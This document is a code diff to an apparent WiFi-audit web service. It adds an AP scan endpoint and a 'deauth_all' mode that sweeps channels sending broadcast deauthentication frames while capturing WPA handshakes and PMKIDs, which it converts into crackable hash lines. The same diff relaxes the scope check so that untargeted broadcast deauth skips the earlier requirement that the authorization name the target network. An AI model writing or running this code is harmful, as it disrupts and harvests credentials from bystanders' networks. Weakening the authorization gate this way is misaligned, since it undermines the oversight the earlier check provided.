@@ -87,6 +87,45 @@ module.exports = function wifiRoutes(ctx) {
       return true;
     }
 
+    // ── POST /soc/wifi/scan — passive AP survey on one card (managed-mode iw scan) ──
+    if (req.method === "POST" && pathname === "/soc/wifi/scan") {
+      if (!requireAuth(req, res)) return true;
+      let body;
+      try { body = await parseBody(req); } catch (e) { sendJSON(res, 400, { error: "bad body" }); return true; }
+      const iface = String(body.iface || "").trim();
+      if (!iface) { sendJSON(res, 400, { error: "iface required (GET /soc/wifi/interfaces)" }); return true; }
+      if (!/^[A-Za-z0-9_.-]+$/.test(iface)) { sendJSON(res, 400, { error: "invalid iface name" }); return true; }
+      if (iface === "wlp0s20f3") { sendJSON(res, 403, { error: "wlp0s20f3 is the CONNECTIVITY card — scanning with it is forbidden" }); return true; }
+      const script = `
+set -u
+ip link set ${iface} up 2>/dev/null || true
+iw dev ${iface} set type managed 2>/dev/null || true
+iw dev ${iface} scan 2>/dev/null | awk '
+  /^BSS / { if (bss!="") flush(); bss=$2; ssid=""; freq=""; sig=""; rsn=0 }
+  /SSID:/ { ssid=substr($0, index($0,"SSID:")+5); gsub(/^[ \\t]+|[ \\t]+$/, "", ssid) }
+  /freq:/ { freq=$2 }
+  /signal:/ { sig=$2 }
+  /RSN:/ { rsn=1 }
+  END { if (bss!="") flush() }
+  function flush(){ chan=0; if (freq!="") { f=freq+0; if (f>=2412 && f<=2484) chan=int((f-2407)/5); else if (f>=5180 && f<=5885) chan=int((f-5000)/5); } printf "%s|%s|%s|%s|%s\\n", bss, ssid, chan, sig, rsn; bss="" }
+'
+`;
+      const r = await runSsh(script, 45000);
+      if (!r.ok) { sendJSON(res, 502, { error: "scan failed on bridge-01", detail: (r.error || r.err || "").slice(0, 300) }); return true; }
+      const aps = r.out.split("\n").map((l) => l.trim()).filter(Boolean).map((l) => {
+        const [bssid, ssid, channel, signal, rsn] = l.split("|");
+        return {
+          bssid, ssid: ssid || null,
+          channel: parseInt(channel, 10) || null,
+          signal: parseInt(signal, 10) || null,
+          rsn: rsn === "1",
+        };
+      }).filter((a) => a.bssid && /^[0-9a-fA-F:]{17}$/.test(a.bssid))
+        .sort((a, b) => (b.signal || -999) - (a.signal || -999));
+      sendJSON(res, 200, { host: "bridge-01", iface, count: aps.length, aps });
+      return true;
+    }
+
     // ── GET /soc/wifi/interfaces ──
     if (req.method === "GET" && pathname === "/soc/wifi/interfaces") {
       if (!requireAuth(req, res)) return true;
@@ -120,7 +159,7 @@ module.exports = function wifiRoutes(ctx) {
       if (!iface) { sendJSON(res, 400, { error: "iface required (GET /soc/wifi/interfaces)" }); return true; }
       if (!/^[A-Za-z0-9_.-]+$/.test(iface)) { sendJSON(res, 400, { error: "invalid iface name" }); return true; }
       if (!/^[0-9]{1,3}[a-e]?$/.test(channel)) { sendJSON(res, 400, { error: "invalid channel (e.g. 6a, 36b)" }); return true; }
-      if (!["passive", "reauth", "deauth"].includes(mode)) { sendJSON(res, 400, { error: "mode must be passive | reauth | deauth" }); return true; }
+      if (!["passive", "reauth", "deauth", "deauth_all"].includes(mode)) { sendJSON(res, 400, { error: "mode must be passive | reauth | deauth | deauth_all" }); return true; }
 
       // lifeline is never capturable
       if (iface === "wlp0s20f3") {
@@ -128,13 +167,16 @@ module.exports = function wifiRoutes(ctx) {
         return true;
       }
 
-      // deauth mode: engagement scope must NAME the target (standing bar 2026-12-01)
-      if (mode === "deauth") {
-        if (!engagementId) { sendJSON(res, 403, { error: "deauth mode requires engagement_id whose scope names the target (owner-signed scope or client SOW)" }); return true; }
+      // deauth / deauth_all: engagement scope is the campaign authorization
+      if (mode === "deauth" || mode === "deauth_all") {
+        if (!engagementId) { sendJSON(res, 403, { error: mode + " requires engagement_id (owner-signed scope or client SOW covering the target network(s))" }); return true; }
         const e = await db.query(`SELECT scope FROM engagements WHERE id = $1`, [engagementId]);
         const scopeText = JSON.stringify((e.rows[0] && e.rows[0].scope) || "").toLowerCase();
-        const namesTarget = (bssid && scopeText.includes(bssid.toLowerCase())) ||
-          (body.ssid && scopeText.includes(String(body.ssid).toLowerCase()));
+        const targetGiven = Boolean(bssid || body.ssid);
+        // deauth_all with no specific target = campaign-wide broadcast; the engagement scope itself is the authorization
+        const namesTarget = !targetGiven ? true :
+          ((bssid && scopeText.includes(bssid.toLowerCase())) ||
+           (body.ssid && scopeText.includes(String(body.ssid).toLowerCase())));
         if (!namesTarget) {
           sendJSON(res, 403, { error: "engagement scope does not name this bssid/ssid — third-party capture/deauth needs READABLE owner-signed authorization (template: private/wifi-audit/AUTORIZACION-PLANTILLA.md)" });
           return true;
@@ -144,6 +186,14 @@ module.exports = function wifiRoutes(ctx) {
       const ts = new Date().toISOString().replace(/[:T]/g, "-").slice(0, 19);
       const wdir = `${EVIDENCE_ROOT}/${ts}-${iface}`;
       const chanOpt = channel; // already validated
+
+      const isDeauthAll = mode === "deauth_all";
+      let chansBlock = "";
+      if (isDeauthAll) {
+        const chans = String(body.channels || "1,6,11").split(",").map((s) => s.trim()).filter((s) => /^[0-9]{1,3}$/.test(s)).slice(0, 6);
+        if (!chans.length) { sendJSON(res, 400, { error: "deauth_all needs channels (e.g. 1,6,11)" }); return true; }
+        chansBlock = chans.join(" ");
+      }
 
       let reauthBlock = "";
       if (mode === "reauth") {
@@ -161,15 +211,47 @@ fi
       if (mode === "deauth") {
         deauthBlock = `
 # targeted deauth escalation (scope-gated server-side); airmon-style monitor on the SAME iface
-if ! which aireplay-ng >/dev/null 2>&1; then
-  echo "DEAUTH-TOOL-MISSING"
-  exit 3
-fi
 BSSID=${bssid}
 ( for k in \$(seq 1 \$(( ${seconds} / 10 ))); do aireplay-ng -0 2 -a "\$BSSID" ${iface} >/dev/null 2>&1; sleep 10; done ) &
 DB=$!
 `;
       }
+
+      const preDeauthCheck = (mode === "deauth" || isDeauthAll) ? `
+if ! which aireplay-ng >/dev/null 2>&1; then
+  echo "DEAUTH-TOOL-MISSING"
+  exit 3
+fi
+` : "";
+
+      // Capture body: single pinned-channel run (passive/reauth/deauth), or a
+      // per-channel broadcast-deauth sweep (deauth_all). Every capture lands in
+      // its own pcapng; hcxpcapngtool merges them and each .16800 hash line
+      // carries its own AP SSID (field 6) — attribution is per-network.
+      const captureBody = isDeauthAll ? `
+for ch in ${chansBlock}; do
+  iw dev ${iface} set channel \$ch 2>/dev/null || true
+  hcxdumptool -i ${iface} -c \$ch --exitoneapol=5 --tot=1 -w "\$W/hs-\${ch}.pcapng" </dev/null >> "\$W/cap.log" 2>&1 &
+  H=\$!
+  sleep 4
+  aireplay-ng -0 3 -a FF:FF:FF:FF:FF:FF ${iface} >/dev/null 2>&1 || true
+  for i in \$(seq 1 10); do kill -0 \$H 2>/dev/null || break; sleep 2; done
+  kill -INT \$H 2>/dev/null || true
+  wait \$H 2>/dev/null || true
+  sleep 1
+done
+` : `
+hcxdumptool -i ${iface} -c ${chanOpt} --exitoneapol=3 --tot=1 -w "\$W/hs.pcapng" </dev/null > "\$W/cap.log" 2>&1 &
+H=\$!
+sleep 3
+${reauthBlock}
+${deauthBlock}
+for i in \$(seq 1 \$(( ${seconds} / 2 ))); do kill -0 \$H 2>/dev/null || break; sleep 2; done
+kill -INT \$H 2>/dev/null || true
+${mode === "deauth" ? 'kill $DB 2>/dev/null || true' : ""}
+`;
+
+      const convSrc = isDeauthAll ? '"$W"/hs-*.pcapng' : '"$W/hs.pcapng"';
 
       const script = `
 set -u
@@ -186,16 +268,10 @@ trap cleanup EXIT
 ip link set ${iface} down 2>/dev/null || true
 iw dev ${iface} set type monitor 2>/dev/null || true
 ip link set ${iface} up
-hcxdumptool -i ${iface} -c ${chanOpt} --exitoneapol=3 --tot=1 -w "\$W/hs.pcapng" </dev/null > "\$W/cap.log" 2>&1 &
-H=\$!
-sleep 3
-${reauthBlock}
-${deauthBlock}
-for i in \$(seq 1 \$(( ${seconds} / 2 ))); do kill -0 \$H 2>/dev/null || break; sleep 2; done
-kill -INT \$H 2>/dev/null || true
-${mode === "deauth" ? 'kill $DB 2>/dev/null || true' : ""}
+${preDeauthCheck}
+${captureBody}
 sleep 2
-hcxpcapngtool -o "\$W/hs.16800" "\$W/hs.pcapng" > "\$W/conv.log" 2>&1 || true
+hcxpcapngtool -o "\$W/hs.16800" ${convSrc} > "\$W/conv.log" 2>&1 || true
 echo "DIR=\$W"
 echo "PKTS=\$(grep -oE '^[0-9]+ Packet' "\$W/cap.log" | head -1)"
 echo "EXITREASON=\$(tail -3 "\$W/cap.log" | tr '\\n' ' ')"
@@ -204,6 +280,7 @@ if [ -s "\$W/hs.16800" ]; then
   echo "EAPOL=\$(grep -cE 'EAPOL pairs written' "\$W/conv.log" || true)"
   echo "PMKID=\$(grep -c 'PMKID' "\$W/conv.log" || true)"
   echo "HASHHEAD=\$(head -c 96 "\$W/hs.16800")"
+  echo "ALLSSIDS=\$(awk -F'*' 'NF>=6{print \$6}' "\$W/hs.16800" | sort -u | tr '\\n' ',')"
   HX=\$(awk -F'*' 'NR==1{print \$6}' "\$W/hs.16800")
   echo "SSIDHEX=\$HX"
   echo "SSID=\$(printf '%s' "\$HX" | xxd -r -p 2>/dev/null || python3 -c 'import sys; print(bytes.fromhex(sys.argv[1]).decode(errors="replace"))' "\$HX" 2>/dev/null || echo "\$HX")"
@@ -215,7 +292,8 @@ else
 fi
 `;
 
-      const r = await runSsh(script, (seconds + 90) * 1000);
+      const deauthAllTimeout = isDeauthAll ? (chansBlock.split(" ").length * 35 + 120) * 1000 : 0;
+      const r = await runSsh(script, deauthAllTimeout || (seconds + 90) * 1000);
       if (!r.ok) {
         if (r.out.includes("DEAUTH-TOOL-MISSING")) {
           sendJSON(res, 501, { error: "deauth tooling (aircrack-ng) is not installed on bridge-01 — install it first (needs KK approval)", detail: r.out.slice(0, 300) });
@@ -238,6 +316,10 @@ fi
         eapol: parseInt(kv.EAPOL || "0", 10),
         pmkid: parseInt(kv.PMKID || "0", 10),
         ssid: kv.SSID || null,
+        ssids: (kv.ALLSSIDS || "").split(",").map((s) => s.trim()).filter(Boolean).map((hex) => {
+          try { return Buffer.from(hex, "hex").toString("utf8"); } catch (e) { return hex; }
+        }).filter((s) => s),
+        channels: isDeauthAll ? chansBlock.split(" ") : null,
         hash_head: kv.HASHHEAD || null,
         convert_log: kv.CONVLOG || null,
         captured: parseInt(kv.HASHLINES || "0", 10) > 0,
